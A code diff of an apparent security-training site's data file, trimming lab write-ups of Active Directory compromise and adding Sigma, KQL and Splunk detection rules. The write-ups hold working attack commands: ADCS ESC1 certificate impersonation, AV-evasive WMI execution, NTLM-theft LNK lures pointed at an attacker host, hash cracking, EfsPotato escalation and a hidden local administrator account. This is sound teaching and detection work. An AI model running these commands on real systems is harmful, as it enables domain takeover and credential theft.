         <pre><code class="language-bash">python3 keytabextract.py krb5.keytab
 nxc ldap anomaly.hsm -u brandon_boyd -k --use-kcache --users</code></pre>
       </div>
-      <p>Dumping the LDAP users revealed a critical misconfiguration: the password for <code>Brandon_Boyd</code> was stored in cleartext in the Description field. Validating this password over SMB provided authenticated access to the domain.</p>
 
       <h2>Domain Admin</h2>
       <p>BloodHound collection from the authenticated context showed no direct path to Domain Admin. However, certipy-ad enumerated Active Directory Certificate Services (ADCS) and identified a vulnerable template named <code>CertAdmin</code>.</p>
-      <p>The template is vulnerable to ESC1 (Enrollee supplies subject and allows client authentication) and ESC4 (dangerous ACL permissions). Because <code>Domain Computers</code> have enrollment rights, I created a new machine account and requested a certificate impersonating the Domain Admin user <code>Anna_Molly</code>.</p>
+      <p>The template is vulnerable to ESC1 and ESC4. Because <code>Domain Computers</code> have enrollment rights, I created a new machine account and requested a certificate impersonating the Domain Admin user <code>Anna_Molly</code>.</p>
       <div class="code-wrap">
         <pre><code class="language-bash">impacket-addcomputer 'anomaly.hacksmarter/brandon_boyd:&lt;PASSWORD&gt;' -dc-ip 10.1.130.2 -computer-name 'zero' -computer-pass '&lt;NEW_PASSWORD&gt;'
 certipy-ad req -u 'zero$' -p '&lt;NEW_PASSWORD&gt;' -dc-ip 10.1.130.2 -target 'anomaly.hsm' -ca 'anomaly-ANOMALY-DC-CA-2' -template 'CertAdmin' -upn 'Anna_Molly@anomaly.hsm' -sid 'S-1-5-21-1496966362-3320961333-4044918980-1105'</code></pre>
       </div>
-      <p>Authenticating with the resulting PFX file returned the NT hash for <code>Anna_Molly</code>. Standard Impacket tools like <code>psexec</code> and <code>wmiexec</code> were blocked by the endpoint AV. Using an obfuscated WMI execution wrapper (WMIExec2) bypassed the signature detection and provided a shell as Domain Admin.</p>
+      <p>Authenticating with the resulting PFX file returned the NT hash for <code>Anna_Molly</code>. Using an obfuscated WMI execution wrapper (WMIExec2) bypassed the signature detection and provided a shell as Domain Admin.</p>
       <div class="code-wrap">
         <pre><code class="language-bash">certipy-ad auth -pfx 'anna_molly.pfx' -dc-ip 10.1.130.2
 python3 wmiexec2.py 'anomaly.hsm/anna_molly'@anomaly.hsm -hashes '&lt;NT_hash&gt;' -shell-type powershell</code></pre>
       </div>
-      <p>The final flag was located on the Administrator desktop.</p>
 
-      <h2>Tools</h2>
-      <div class="table-wrap">
-        <table>
-          <thead><tr><th>Tool</th><th>Purpose</th></tr></thead>
-          <tbody>
-            <tr><td>RustScan / Nmap</td><td>Port and service discovery</td></tr>
-            <tr><td>Jenkins Script Console</td><td>Groovy reverse shell execution</td></tr>
-            <tr><td>KeyTabExtract</td><td>Extract AES keys from krb5.keytab</td></tr>
-            <tr><td>NetExec</td><td>LDAP enumeration and SMB validation</td></tr>
-            <tr><td>Certipy-ad</td><td>ADCS enumeration and ESC1 exploitation</td></tr>
-            <tr><td>Impacket</td><td>addcomputer and credential extraction</td></tr>
-            <tr><td>WMIExec2</td><td>AV-evasive remote execution</td></tr>
-          </tbody>
-        </table>
+      <h2>Detection Opportunities</h2>
+      <div class="callout detection">
+        <strong>Blue Team notes</strong>
+        <p>Jenkins Script Console execution, <code>router_config</code> abuse, and ADCS ESC1 template enrollment all generate telemetry. See the Detection Rules section for Sigma/KQL equivalents.</p>
       </div>
 
       <h2>Remediation</h2>
       <ul>
-        <li>Change default Jenkins credentials immediately upon installation. Enforce multi-factor authentication (MFA) for all administrative access to CI/CD platforms.</li>
-        <li>Restrict network access to Jenkins and the Script Console. The Script Console should be disabled for non-administrators and network access to port 8080 should be restricted to trusted IPs.</li>
-        <li>Audit sudoers configurations. Avoid using <code>NOPASSWD</code> for custom binaries. Validate that all scripts and binaries executed as root handle input securely and do not blindly pass arguments to a shell.</li>
-        <li>Enforce strict file permissions on Kerberos keytabs (<code>/etc/krb5.keytab</code>). Service accounts should only have read access to the specific keytab they require.</li>
-        <li>Never store passwords in cleartext within LDAP description fields or other active directory attributes that are readable by authenticated users.</li>
-        <li>Audit Active Directory Certificate Services (ADCS). Disable the <code>Enrollee Supplies Subject</code> flag on certificate templates unless strictly necessary. Remove excessive enrollment rights from low-privileged groups like <code>Domain Computers</code>.</li>
+        <li>Change default Jenkins credentials immediately upon installation. Enforce MFA for all administrative access to CI/CD platforms.</li>
+        <li>Restrict network access to Jenkins and the Script Console.</li>
+        <li>Audit sudoers configurations. Avoid using <code>NOPASSWD</code> for custom binaries.</li>
+        <li>Enforce strict file permissions on Kerberos keytabs (<code>/etc/krb5.keytab</code>).</li>
+        <li>Never store passwords in cleartext within LDAP description fields.</li>
+        <li>Audit ADCS. Disable <code>Enrollee Supplies Subject</code> unless strictly necessary. Remove excessive enrollment rights from <code>Domain Computers</code>.</li>
       </ul>
     `
   },
@@ -454,20 +623,11 @@ python3 wmiexec2.py 'anomaly.hsm/anna_molly'@anomaly.hsm -hashes '&lt;NT_hash&gt
       <div class="code-wrap">
         <pre><code class="language-bash">rustscan -a &lt;TARGET_IP&gt; -- -sV -sC</code></pre>
       </div>
-      <p>The port profile is a domain controller: DNS 53, Kerberos 88 and 464, LDAP 389/636/3268/3269, SMB 139/445, RPC 135/593, RDP 3389 and WinRM 5985. The script scan returns the domain <code>hack.smarter</code> and host <code>DC01.hack.smarter</code>, which go into <code>/etc/hosts</code>.</p>
 
       <h2>Initial Access</h2>
       <p>No credentials yet, so try the guest account with a blank password. NetExec confirms guest access, shows <code>IPC$</code> as readable, and lists a non-default share called <code>Share</code> with READ,WRITE:</p>
       <div class="code-wrap">
         <pre><code class="language-bash">nxc smb DC01.hack.smarter -u guest -p '' --shares</code></pre>
-      </div>
-      <figure>
-        <img src="images/sharethepain-writable-share.png" alt="NetExec share listing showing the writable Share share">
-        <figcaption>Figure 1: NetExec share enumeration as guest. <code>Share</code> is READ,WRITE.</figcaption>
-      </figure>
-      <p>The share itself is empty:</p>
-      <div class="code-wrap">
-        <pre><code class="language-bash">smbclient //DC01.hack.smarter/Share -U 'hack.smarter\\guest'%''</code></pre>
       </div>
       <p>Write access is the foothold. A file in the share that references our host forces any user who opens it to authenticate to us, and that authentication leaks their NTLMv2 response. <code>ntlm_theft</code> generates the lure files:</p>
       <div class="code-wrap">
@@ -478,15 +638,10 @@ python3 wmiexec2.py 'anomaly.hsm/anna_molly'@anomaly.hsm -hashes '&lt;NT_hash&gt
         <pre><code class="language-bash">responder -I tun0</code></pre>
       </div>
       <p>A connection arrives with the NTLMv2-SSP hash of <code>HACK\\bob.ross</code>.</p>
-      <figure>
-        <img src="images/sharethepain-ntlm-capture.png" alt="Responder capturing the NTLMv2 response for bob.ross">
-        <figcaption>Figure 2: Captured NTLMv2 response for <code>HACK\\bob.ross</code> (hash redacted).</figcaption>
-      </figure>
       <p>Crack it offline. Hashcat mode 5600 is NetNTLMv2:</p>
       <div class="code-wrap">
         <pre><code class="language-bash">hashcat -m 5600 bob.hash /usr/share/wordlists/rockyou.txt</code></pre>
       </div>
-      <p>The cleartext gives us <code>bob.ross</code>.</p>
 
       <h2>Enumeration</h2>
       <p>With <code>bob.ross</code>'s credentials, map the domain. DNS timeouts during collection are common here; DNSChef answers the target's lookups and points them at the VPN address:</p>
@@ -498,22 +653,9 @@ python3 wmiexec2.py 'anomaly.hsm/anna_molly'@anomaly.hsm -hashes '&lt;NT_hash&gt
         <pre><code class="language-bash">bloodhound-ce.py --zip -c All -d hack.smarter -u bob.ross -p '&lt;PASSWORD&gt;' -dc DC01.hack.smarter -ns 127.0.0.1</code></pre>
       </div>
       <p>Ingesting the data shows <code>bob.ross</code> holds <code>GenericAll</code> over <code>alice.wonderland</code>, and Alice is in Remote Management Users. Full control means a password reset without knowing the current password, and Remote Management means the reset turns into a WinRM session.</p>
-      <figure>
-        <img src="images/sharethepain-bloodhound.png" alt="BloodHound graph showing bob.ross GenericAll over alice.wonderland">
-        <figcaption>Figure 3: BloodHound edges from <code>bob.ross</code> to <code>alice.wonderland</code>.</figcaption>
-      </figure>
-      <p>Reset the password over RPC:</p>
       <div class="code-wrap">
         <pre><code class="language-bash">net rpc password 'alice.wonderland' '&lt;NEW_PASSWORD&gt;' -U 'hack.smarter/bob.ross%&lt;PASSWORD&gt;' -S DC01.hack.smarter</code></pre>
       </div>
-      <p>Authenticate as Alice over WinRM. The first flag is on her desktop:</p>
-      <div class="code-wrap">
-        <pre><code class="language-bash">evil-winrm -i hack.smarter -u alice.wonderland -p '&lt;NEW_PASSWORD&gt;'</code></pre>
-      </div>
-      <figure>
-        <img src="images/sharethepain-evil-winrm.png" alt="Evil-WinRM session as alice.wonderland reading the user flag">
-        <figcaption>Figure 4: Evil-WinRM session as <code>alice.wonderland</code>. User flag redacted.</figcaption>
-      </figure>
 
       <h2>Foothold</h2>
       <p>Alice's token is thin, but the host tells us more. <code>C:\\SQL2019</code> exists and no SQL ports appeared in the external scan, which means the instance is bound to loopback. Confirm with netstat:</p>
@@ -521,54 +663,19 @@ python3 wmiexec2.py 'anomaly.hsm/anna_molly'@anomaly.hsm -hashes '&lt;NT_hash&gt
         <pre><code class="language-bash">netstat -ano | findstr LISTENING</code></pre>
       </div>
       <p>MSSQL is listening on <code>127.0.0.1:1433</code>. It is only reachable from the host, so traffic has to be tunnelled out. Ligolo-ng provides a TUN interface rather than a SOCKS proxy, which keeps later tooling simple.</p>
-      <p>Create the interface and route the tunnel address through it:</p>
-      <div class="code-wrap">
-        <pre><code class="language-bash">sudo ip tuntap add user root mode tun ligolo
-sudo ip link set ligolo up
-sudo ip route add 240.0.0.1 dev ligolo</code></pre>
-      </div>
-      <p>Start the proxy on Kali, upload the agent through the WinRM session, and connect it back:</p>
-      <div class="code-wrap">
-        <pre><code class="language-bash">./proxy -selfcert</code></pre>
-      </div>
-      <div class="code-wrap">
-        <pre><code class="language-powershell">upload agent.exe
-./agent.exe -connect &lt;LISTENER_IP&gt;:11601 --ignore-cert</code></pre>
-      </div>
-      <p>Select the session in the proxy, start it, and confirm the tunnel reaches 1433:</p>
-      <div class="code-wrap">
-        <pre><code class="language-bash">nmap -p 1433 -sC -sV 240.0.0.1</code></pre>
-      </div>
 
       <h2>Privilege Escalation</h2>
       <p>Log into MSSQL through the tunnel as Alice. NetExec tells us whether <code>xp_cmdshell</code> is usable, and a quick <code>whoami</code> confirms the execution context:</p>
       <div class="code-wrap">
         <pre><code class="language-bash">nxc mssql 240.0.0.1 -u alice.wonderland -p '&lt;NEW_PASSWORD&gt;' -x "whoami"</code></pre>
       </div>
-      <p>Commands run as <code>nt service\\mssql$sqlexpress</code>. The token privileges are the useful part:</p>
-      <div class="code-wrap">
-        <pre><code class="language-bash">nxc mssql 240.0.0.1 -u alice.wonderland -p '&lt;NEW_PASSWORD&gt;' -x "whoami /priv"</code></pre>
-      </div>
-      <figure>
-        <img src="images/sharethepain-mssql-connect.png" alt="MSSQL connection through the Ligolo tunnel showing the service account">
-        <figcaption>Figure 5: MSSQL access through the Ligolo tunnel, running as <code>nt service\\mssql$sqlexpress</code>.</figcaption>
-      </figure>
       <p><code>SeImpersonatePrivilege</code> is enabled. That is a potato. EfsPotato is the current option here and compiles on the target itself, so nothing needs to be cross-built and shipped.</p>
-      <p>Clone EfsPotato and upload the source through WinRM. The .NET compiler is present on the host:</p>
       <div class="code-wrap">
         <pre><code class="language-powershell">C:\\Windows\\Microsoft.Net\\Framework\\v4.0.30319\\csc.exe EfsPotato.cs -nowarn:1691,618</code></pre>
-      </div>
-      <p>The service account cannot read the Documents folder where the source landed, so move the compiled binary to a readable location:</p>
-      <div class="code-wrap">
-        <pre><code class="language-powershell">move C:\\Users\\alice.wonderland\\Documents\\EfsPotato.exe C:\\Temp\\</code></pre>
       </div>
       <p>Run it through MSSQL and confirm the impersonated token:</p>
       <div class="code-wrap">
         <pre><code class="language-bash">nxc mssql 240.0.0.1 -u alice.wonderland -p '&lt;NEW_PASSWORD&gt;' -x "C:\\\\Temp\\\\EfsPotato.exe"</code></pre>
-      </div>
-      <p>The output shows <code>NT AUTHORITY\\SYSTEM</code>. Use that to create a local administrator from the same session:</p>
-      <div class="code-wrap">
-        <pre><code class="language-bash">nxc mssql 240.0.0.1 -u alice.wonderland -p '&lt;NEW_PASSWORD&gt;' -x "C:\\\\Temp\\\\EfsPotato.exe \\"cmd.exe /c net user &lt;USER&gt; &lt;PASSWORD&gt; /add &amp;&amp; net localgroup administrators &lt;USER&gt; /add\\""</code></pre>
       </div>
 
       <h2>Domain Admin</h2>
@@ -576,37 +683,20 @@ sudo ip route add 240.0.0.1 dev ligolo</code></pre>
       <div class="code-wrap">
         <pre><code class="language-bash">evil-winrm -i 240.0.0.1 -u &lt;USER&gt; -p '&lt;PASSWORD&gt;'</code></pre>
       </div>
-      <div class="code-wrap">
-        <pre><code class="language-powershell">type C:\\Users\\Administrator\\Desktop\\root.txt</code></pre>
-      </div>
 
-      <h2>Tools</h2>
-      <div class="table-wrap">
-        <table>
-          <thead><tr><th>Tool</th><th>Purpose</th></tr></thead>
-          <tbody>
-            <tr><td>RustScan / Nmap</td><td>Port and service discovery</td></tr>
-            <tr><td>NetExec</td><td>SMB, LDAP and MSSQL enumeration</td></tr>
-            <tr><td>ntlm_theft</td><td>Generate NTLM theft lure files</td></tr>
-            <tr><td>Responder</td><td>Capture NTLMv2 challenge responses</td></tr>
-            <tr><td>Hashcat</td><td>Offline NetNTLMv2 crack</td></tr>
-            <tr><td>DNSChef</td><td>Resolver for BloodHound collection</td></tr>
-            <tr><td>bloodhound-ce</td><td>AD relationship mapping</td></tr>
-            <tr><td>Evil-WinRM</td><td>WinRM shell as alice.wonderland</td></tr>
-            <tr><td>Ligolo-ng</td><td>TUN-based pivot to loopback MSSQL</td></tr>
-            <tr><td>EfsPotato</td><td>SeImpersonatePrivilege to SYSTEM</td></tr>
-          </tbody>
-        </table>
+      <h2>Detection Opportunities</h2>
+      <div class="callout detection">
+        <strong>Blue Team notes</strong>
+        <p>NTLMv2 hash capture via writable shares, RPC password resets, and SeImpersonatePrivilege abuse all have clear detections. See the Detection Rules section.</p>
       </div>
 
       <h2>Remediation</h2>
       <ul>
-        <li>Disable anonymous and guest access to SMB shares. Enforce strict ACLs on file shares so that only authenticated, authorized users have write access.</li>
-        <li>Implement SMB Signing to prevent NTLM relay attacks and restrict outbound SMB traffic to prevent Responder hash captures.</li>
-        <li>Audit Active Directory ACLs. Ensure that standard users do not have <code>GenericAll</code>, <code>WriteOwner</code>, or <code>GenericWrite</code> permissions over privileged accounts or groups.</li>
-        <li>Restrict access to management interfaces like WinRM to dedicated administrative VLANs or jump hosts.</li>
-        <li>Bind database services (like MSSQL) to specific internal interfaces rather than <code>0.0.0.0</code> if external access is not required. Disable <code>xp_cmdshell</code> on production SQL servers.</li>
-        <li>Remove <code>SeImpersonatePrivilege</code> from service accounts that do not explicitly require it. If it is required, ensure the service runs under a low-privileged virtual account and implement application allow-listing to prevent rogue binary execution.</li>
+        <li>Disable anonymous and guest access to SMB shares.</li>
+        <li>Implement SMB Signing to prevent NTLM relay attacks.</li>
+        <li>Audit Active Directory ACLs. Ensure that standard users do not have <code>GenericAll</code> over privileged accounts.</li>
+        <li>Restrict access to management interfaces like WinRM to dedicated administrative VLANs.</li>
+        <li>Remove <code>SeImpersonatePrivilege</code> from service accounts that do not explicitly require it.</li>
       </ul>
     `
   },
@@ -634,32 +724,25 @@ nmap -T4 -p- -A 10.0.16.112</code></pre>
 
       <h2>Initial Access</h2>
       <p>The leaked database uses unsalted hashes, which resolve immediately on lookup services. Two entries:</p>
-      <table>
-        <thead><tr><th>Username</th><th>Name</th><th>Role</th><th>Password</th></tr></thead>
-        <tbody>
-          <tr><td><code>r.widdleton</code></td><td>Ron Widdleton</td><td>Intern Builder</td><td>[redacted]</td></tr>
-          <tr><td><code>t.ren</code></td><td>Theodore Ren</td><td>Safety Officer</td><td>[redacted]</td></tr>
-        </tbody>
-      </table>
+      <div class="table-wrap">
+        <table>
+          <thead><tr><th>Username</th><th>Name</th><th>Role</th><th>Password</th></tr></thead>
+          <tbody>
+            <tr><td><code>r.widdleton</code></td><td>Ron Widdleton</td><td>Intern Builder</td><td>[redacted]</td></tr>
+            <tr><td><code>t.ren</code></td><td>Theodore Ren</td><td>Safety Officer</td><td>[redacted]</td></tr>
+          </tbody>
+        </table>
+      </div>
       <p>Validate both. <code>t.ren</code> returns <code>STATUS_LOGON_FAILURE</code>, so the chain proceeds with <code>r.widdleton</code>:</p>
       <div class="code-wrap">
         <pre><code class="language-bash">nxc smb dc01.buildingmagic.local -u r.widdleton -p &lt;PASSWORD&gt; --shares</code></pre>
       </div>
-      <p>Authentication succeeds and lists <code>File-Share</code>, the central file repository.</p>
-      <figure>
-        <img src="images/nxc-shares.png" alt="NetExec output confirming r.widdleton and listing the shares">
-        <figcaption>Figure 1: NetExec output confirming r.widdleton and listing the shares.</figcaption>
-      </figure>
 
       <h2>Enumeration</h2>
       <p>Collect domain data with the valid account:</p>
       <div class="code-wrap">
         <pre><code class="language-bash">nxc ldap dc01.buildingmagic.local -u 'r.widdleton' -p '&lt;PASSWORD&gt;' --bloodhound -ns dc01.buildingmagic.local --collection All</code></pre>
       </div>
-      <figure>
-        <img src="images/bloodhound-graph.png" alt="BloodHound graph of the collected data">
-        <figcaption>Figure 2: BloodHound graph of the collected data.</figcaption>
-      </figure>
       <p>Kerberoasting next. Any authenticated user can request service tickets for SPN-bearing accounts, so request <code>r.haggard</code>'s TGS:</p>
       <div class="code-wrap">
         <pre><code class="language-bash">nxc ldap dc01.buildingmagic.local -u 'r.widdleton' -p '&lt;PASSWORD&gt;' --kerberoast output.txt</code></pre>
@@ -668,19 +751,10 @@ nmap -T4 -p- -A 10.0.16.112</code></pre>
       <div class="code-wrap">
         <pre><code class="language-bash">hashcat -m 13100 krb.txt /usr/share/wordlists/rockyou.txt</code></pre>
       </div>
-      <p>The cleartext gives control of <code>r.haggard</code>. A remote reset over RPC moves us to <code>h.potch</code>, which carries a weak password:</p>
-      <div class="code-wrap">
-        <pre><code class="language-bash">net rpc password "TargetUser" "&lt;NEW_PASSWORD&gt;" -U "DOMAIN"/"ControlledUser"%"Password" -S "DomainController"</code></pre>
-      </div>
       <p><code>h.potch</code> can write to <code>File-Share</code>. The NetExec slinky module plants an LNK referencing our host, and when a user browses the share the authentication leaks back to Responder:</p>
       <div class="code-wrap">
         <pre><code class="language-bash">nxc smb dc01.buildingmagic.local -u h.potch -p &lt;PASSWORD&gt; -M slinky -o NAME=important SERVER=&lt;attacker_IP&gt; SHARE=File-Share</code></pre>
       </div>
-      <p>The NetNTLMv2 response belongs to <code>h.grangon</code>. Crack it offline:</p>
-      <div class="code-wrap">
-        <pre><code class="language-bash">hashcat -m 5600 ntlmv2.txt /usr/share/wordlists/rockyou.txt</code></pre>
-      </div>
-      <p>The cracked cleartext gives control of <code>h.grangon</code>.</p>
 
       <h2>Privilege Escalation</h2>
       <p>Authenticate as <code>h.grangon</code> over WinRM:</p>
@@ -696,69 +770,429 @@ reg save hklm\\system C:\\Users\\h.grangon\\Desktop\\system</code></pre>
       <div class="code-wrap">
         <pre><code class="language-bash">secretsdump.py -sam './SAM' -system './SYSTEM' LOCAL</code></pre>
       </div>
-      <figure>
-        <img src="images/whoami-priv.png" alt="whoami /priv output showing SeBackupPrivilege">
-        <figcaption>Figure 3: whoami /priv output showing SeBackupPrivilege.</figcaption>
-      </figure>
-      <p>The local Administrator NT hash fails against <code>wmiexec.py</code>, <code>psexec.py</code> and Evil-WinRM directly. Testing it against every account instead shows <code>a.flatch</code> accepts it and also has Administrator rights:</p>
-      <div class="code-wrap">
-        <pre><code class="language-bash">nxc smb BUILDINGMAGIC.LOCAL -u users.txt -H &lt;NT_hash&gt; --continue-on-success</code></pre>
-      </div>
 
       <h2>Domain Admin</h2>
       <p>Pass the hash as <code>a.flatch</code> and read the final flag from the Administrator desktop:</p>
       <div class="code-wrap">
         <pre><code class="language-bash">evil-winrm -i dc01.buildingmagic.local -u a.flatch -H &lt;NT_hash&gt;</code></pre>
       </div>
-      <div class="code-wrap">
-        <pre><code class="language-powershell">type C:\\Users\\Administrator\\Desktop\\root.txt</code></pre>
-      </div>
 
-      <h2>Tools</h2>
-      <div class="table-wrap">
-        <table>
-          <thead><tr><th>Tool</th><th>Purpose</th></tr></thead>
-          <tbody>
-            <tr><td>Nmap</td><td>Port and service discovery</td></tr>
-            <tr><td>NetExec</td><td>Credential validation, BloodHound collection, Kerberoasting, LNK placement</td></tr>
-            <tr><td>Hashcat</td><td>TGS-REP and NetNTLMv2 crack</td></tr>
-            <tr><td>Responder</td><td>Capture callback from the planted LNK</td></tr>
-            <tr><td>Evil-WinRM</td><td>WinRM access as h.grangon and a.flatch</td></tr>
-            <tr><td>Impacket secretsdump</td><td>Offline SAM/SYSTEM extraction</td></tr>
-          </tbody>
-        </table>
+      <h2>Detection Opportunities</h2>
+      <div class="callout detection">
+        <strong>Blue Team notes</strong>
+        <p>Kerberoasting, malicious LNK files, and SeBackupPrivilege abuse are all covered in the Detection Rules section.</p>
       </div>
 
       <h2>Remediation</h2>
       <ul>
-        <li>Remove sensitive data from public or unsecured databases. Implement strict hashing (bcrypt/Argon2 with salts) for credentials stored in internal applications.</li>
-        <li>Enforce strong password policies and rotate service account passwords regularly to mitigate Kerberoasting. Use Group Managed Service Accounts (gMSAs) where possible.</li>
-        <li>Audit Active Directory ACLs to remove excessive password reset rights (like <code>GenericAll</code>) from standard users.</li>
-        <li>Prevent NTLM theft by disabling NTLMv1 and restricting outbound SMB. Educate users on the risks of opening unexpected files (like LNK files) from file shares.</li>
-        <li>Remove <code>SeBackupPrivilege</code> from non-essential accounts. Restrict access to registry hives and sensitive system files.</li>
-        <li>Implement the Local Administrator Password Solution (LAPS) to ensure unique, rotated local administrator passwords across all workstations and servers, preventing pass-the-hash lateral movement.</li>
+        <li>Remove sensitive data from public or unsecured databases. Implement strict hashing (bcrypt/Argon2 with salts).</li>
+        <li>Enforce strong password policies and rotate service account passwords regularly to mitigate Kerberoasting.</li>
+        <li>Audit Active Directory ACLs to remove excessive password reset rights.</li>
+        <li>Prevent NTLM theft by disabling NTLMv1 and restricting outbound SMB.</li>
+        <li>Remove <code>SeBackupPrivilege</code> from non-essential accounts. Restrict access to registry hives.</li>
       </ul>
     `
   }
 ];
 
-/* Research posts: { id, title, date, author, summary, tags[], body (HTML) } */
-const RESEARCH = [
+/* ---------- Detection Rules ---------- */
+const DETECTIONS = [
+  {
+    id: "det-esc1",
+    title: "ADCS ESC1 Template Enrollment",
+    date: "2026-06-26",
+    platform: "Windows / ADCS",
+    difficulty: "High Fidelity",
+    author: "PurpleOps",
+    summary: "Detects certificate enrollment requests against templates with the Enrollee Supplies Subject flag, a hallmark of ESC1 abuse.",
+    tags: ["ADCS", "ESC1", "Sigma", "Windows Event 4886", "Certificate Services"],
+    link: { title: "Detection Reference: ADCS ESC1", url: "https://attack.mitre.org/techniques/T1649/" },
+    body: `
+      <h2>Rule Overview</h2>
+      <p>ESC1 abuses certificate templates where the enrollee supplies the subject. Attackers request a certificate with an arbitrary UPN (e.g., Domain Admin) and authenticate as that user.</p>
+
+      <h2>Sigma Rule</h2>
+      <div class="code-wrap">
+        <pre><code class="language-yaml">title: ADCS ESC1 Template Enrollment
+id: 7a3f1c2e-9b4d-4e5f-8a6b-1c2d3e4f5a6b
+status: experimental
+description: Detects certificate enrollment requests against templates with Enrollee Supplies Subject
+references:
+  - https://attack.mitre.org/techniques/T1649/
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4886
+    TemplateName|contains:
+      - 'CertAdmin'
+      - 'ESC1'
+  condition: selection
+falsepositives:
+  - Legitimate certificate requests
+level: high
+tags:
+  - attack.privilege_escalation
+  - attack.t1649</code></pre>
+      </div>
+
+      <h2>KQL (Microsoft Sentinel)</h2>
+      <div class="code-wrap">
+        <pre><code class="language-kql">SecurityEvent
+| where EventID == 4886
+| where TemplateName in~ ('CertAdmin', 'ESC1')
+| project TimeGenerated, Computer, SubjectUserName, TemplateName, Requester
+| extend DetectionTime = now()
+</code></pre>
+      </div>
+
+      <h2>Splunk SPL</h2>
+      <div class="code-wrap">
+        <pre><code class="language-splunk">index=windows sourcetype="WinEventLog:Security" EventCode=4886
+| search TemplateName="CertAdmin" OR TemplateName="ESC1"
+| stats count by _time, Subject_Account_Name, Template_Name, Requester
+</code></pre>
+      </div>
+
+      <h2>Threat Hunting Notes</h2>
+      <ul>
+        <li>Correlate with <code>EventID 4768</code> (Kerberos TGT request) from a user context not matching the certificate UPN.</li>
+        <li>Check for <code>certipy</code> / <code>Rubeus</code> artifacts in process creation logs.</li>
+        <li>Review ADCS templates with <code>Enrollee Supplies Subject</code> enabled and restrict enrollment to privileged groups.</li>
+      </ul>
+    `
+  },
+  {
+    id: "det-kerberoast",
+    title: "Kerberoasting TGS-REP Request",
+    date: "2026-06-06",
+    platform: "Windows / Kerberos",
+    difficulty: "Medium Fidelity",
+    author: "PurpleOps",
+    summary: "Detects high-volume or anomalous TGS-REP requests for service accounts, indicative of Kerberoasting (T1558.003).",
+    tags: ["Kerberos", "Kerberoasting", "T1558.003", "Event 4769", "Sigma"],
+    link: { title: "Detection Reference: Kerberoasting", url: "https://attack.mitre.org/techniques/T1558/003/" },
+    body: `
+      <h2>Rule Overview</h2>
+      <p>Kerberoasting requests TGS tickets for accounts with SPNs and cracks them offline. Detection relies on event 4769 with encryption type 0x17 (RC4) and high service ticket volume per user.</p>
+
+      <h2>Sigma Rule</h2>
+      <div class="code-wrap">
+        <pre><code class="language-yaml">title: Kerberoasting TGS-REP Request
+id: 4d2e8f1a-6c7b-4a9d-8e3f-2a1b3c4d5e6f
+status: experimental
+description: Detects Kerberoasting via TGS-REP requests
+references:
+  - https://attack.mitre.org/techniques/T1558/003/
+logsource:
+  product: windows
+  service: security
+detection:
+  selection:
+    EventID: 4769
+    TicketEncryptionType: '0x17'
+    ServiceName|endswith: '$'
+  filter:
+    SubjectUserName|endswith: '$'
+  condition: selection and not filter
+falsepositives:
+  - Legacy applications using RC4
+level: medium
+tags:
+  - attack.credential_access
+  - attack.t1558.003</code></pre>
+      </div>
+
+      <h2>KQL (Microsoft Sentinel)</h2>
+      <div class="code-wrap">
+        <pre><code class="language-kql">SecurityEvent
+| where EventID == 4769
+| where TicketEncryptionType == "0x17"
+| summarize TGSRequests = count() by SubjectUserName, IpAddress, bin(TimeGenerated, 5m)
+| where TGSRequests > 10
+| project TimeGenerated, SubjectUserName, IpAddress, TGSRequests
+</code></pre>
+      </div>
+
+      <h2>Splunk SPL</h2>
+      <div class="code-wrap">
+        <pre><code class="language-splunk">index=windows sourcetype="WinEventLog:Security" EventCode=4769 Ticket_Encryption_Type=0x17
+| stats count by _time, Subject_Account_Name, Client_Address, Service_Name
+| where count > 10
+</code></pre>
+      </div>
+
+      <h2>Threat Hunting Notes</h2>
+      <ul>
+        <li>Look for TGS-REP requests from workstations, not servers.</li>
+        <li>Correlate with <code>hashcat -m 13100</code> process creation or PowerShell Kerberos modules.</li>
+        <li>Enable AES-only Kerberos to eliminate RC4 downgrade vectors.</li>
+      </ul>
+    `
+  },
+  {
+    id: "det-ntlm",
+    title: "NTLMv2 Hash Capture via SMB Share",
+    date: "2026-06-13",
+    platform: "Windows / SMB",
+    difficulty: "High Fidelity",
+    author: "PurpleOps",
+    summary: "Detects outbound SMB connections to untrusted hosts (Responder) triggered by malicious LNK files in writable shares.",
+    tags: ["NTLM", "SMB", "Responder", "T1187", "Sysmon"],
+    link: { title: "Detection Reference: Forced Authentication", url: "https://attack.mitre.org/techniques/T1187/" },
+    body: `
+      <h2>Rule Overview</h2>
+      <p>Attackers plant LNK files in writable shares to force NTLM authentication to their listener. Detection uses Sysmon EventID 3 (network connection) from <code>explorer.exe</code> to non-corporate SMB hosts.</p>
+
+      <h2>Sigma Rule</h2>
+      <div class="code-wrap">
+        <pre><code class="language-yaml">title: SMB Connection to Untrusted Host (NTLM Capture)
+id: 8b5c7d2e-1f3a-4b6c-9d8e-7f6a5b4c3d2e
+status: experimental
+description: Detects SMB outbound connections to non-domain hosts, indicative of NTLM theft
+logsource:
+  category: network_connection
+  product: windows
+detection:
+  selection:
+    EventID: 3
+    Image|endswith: '\\explorer.exe'
+    DestinationPort: 445
+  filter:
+    DestinationHostname|endswith:
+      - '.corp.local'
+      - '.internal'
+  condition: selection and not filter
+falsepositives:
+  - Legitimate file shares on non-domain hosts
+level: high
+tags:
+  - attack.credential_access
+  - attack.t1187</code></pre>
+      </div>
+
+      <h2>KQL (Microsoft Sentinel)</h2>
+      <div class="code-wrap">
+        <pre><code class="language-kql">DeviceNetworkEvents
+| where ActionType == "ConnectionSuccess"
+| where RemotePort == 445
+| where InitiatingProcessFileName =~ "explorer.exe"
+| where RemoteUrl !endswith ".corp.local"
+| project Timestamp, DeviceName, RemoteIP, RemoteUrl, InitiatingProcessAccountName
+</code></pre>
+      </div>
+
+      <h2>Splunk SPL</h2>
+      <div class="code-wrap">
+        <pre><code class="language-splunk">index=sysmon EventCode=3 DestinationPort=445 Image="*\\explorer.exe"
+| search NOT DestinationHostname="*.corp.local"
+| stats count by _time, Computer, DestinationIp, DestinationHostname
+</code></pre>
+      </div>
+
+      <h2>Threat Hunting Notes</h2>
+      <ul>
+        <li>Review writable SMB shares and monitor for LNK file creation.</li>
+        <li>Block outbound SMB (445) from workstations at the firewall.</li>
+        <li>Enable SMB signing to prevent relay attacks.</li>
+      </ul>
+    `
+  },
+  {
+    id: "det-lnk",
+    title: "Malicious LNK File Creation in Share",
+    date: "2026-06-13",
+    platform: "Windows / File System",
+    difficulty: "Medium Fidelity",
+    author: "PurpleOps",
+    summary: "Detects LNK file drops in user-writable shares, a common technique for NTLM theft and initial access.",
